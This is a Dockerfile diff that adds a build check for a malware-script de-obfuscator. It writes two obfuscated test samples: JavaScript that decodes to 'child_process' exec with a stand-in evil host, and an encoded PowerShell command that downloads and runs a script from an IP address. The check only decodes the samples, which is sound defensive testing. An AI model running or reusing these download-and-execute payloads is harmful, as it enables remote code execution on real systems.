@@ -514,7 +514,14 @@ COPY msocr /usr/local/lib/python3.12/site-packages/msocr
 RUN python3 /usr/local/lib/python3.12/site-packages/msweb/check.py
 # A real reading, so a missing model or library fails the build here.
 RUN python3 -c "from PIL import Image, ImageDraw, ImageFont; import glob, msocr; f=ImageFont.truetype(glob.glob('/usr/share/fonts/truetype/**/DejaVuSans.ttf', recursive=True)[0], 40); im=Image.new('RGB',(900,200),'white'); ImageDraw.Draw(im).text((40,70),'Invoice 4521 is due on Friday',font=f,fill='black'); im.save('/tmp/ocrcheck.png'); r=msocr.read_image('/tmp/ocrcheck.png'); print('msocr', msocr.VERSION, r); assert r['engine']=='ppocr' and 'Invoice 4521' in r['text']" && rm -f /tmp/ocrcheck.png
-RUN python3 -c "import msre; from msre import core, gosym, native, managed, info, strings, unpack, gdb; print('msre', msre.VERSION); import mscompile; print('mscompile', mscompile.VERSION)"
+RUN python3 -c "import msre; from msre import core, gosym, native, managed, info, strings, unpack, gdb, script, triage; print('msre', msre.VERSION); import mscompile; print('mscompile', mscompile.VERSION)"
+# The script de-obfuscator really decodes: a string table behind a decoder
+# function (JavaScript, run in an empty interpreter) and a PowerShell layer.
+RUN mkdir -p /tmp/dq && cd /tmp/dq \
+    && printf '%s\n' 'function d(i){var t=[[105,118,119,116,118,60,40,39,113,36,110,122,100,98,33,100,126,98,60,115],[98,106,106,104,97,89,119,122,102,105,110,127,126]];var s="";for(var j=0;j<t[i].length;j++)s+=String.fromCharCode(t[i][j]^(j+1));return s}' 'var u=d(0);var m=require(d(1));m.exec(d(0));console.log(d(0),d(1),d(0),d(1));' > a.js \
+    && printf '%s\n' 'powershell -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AOQAxAC4AOQAyAC4AMgA0ADAALgAxADEALwBhACcAKQA=' > b.bat \
+    && python3 -c "from msre import script; a=script.deobfuscate('/tmp/dq/a.js', out_dir='/tmp/dq/o'); b=script.deobfuscate('/tmp/dq/b.bat', out_dir='/tmp/dq/o'); print(a.get('stringDecoders'), a['_strings'][:3], b['_strings'][:1]); assert a.get('stringDecoders') and 'child_process' in a['_strings'] and '91.92.240.11' in b['_text']" \
+    && rm -rf /tmp/dq
 
 USER sandbox
 WORKDIR /tmp
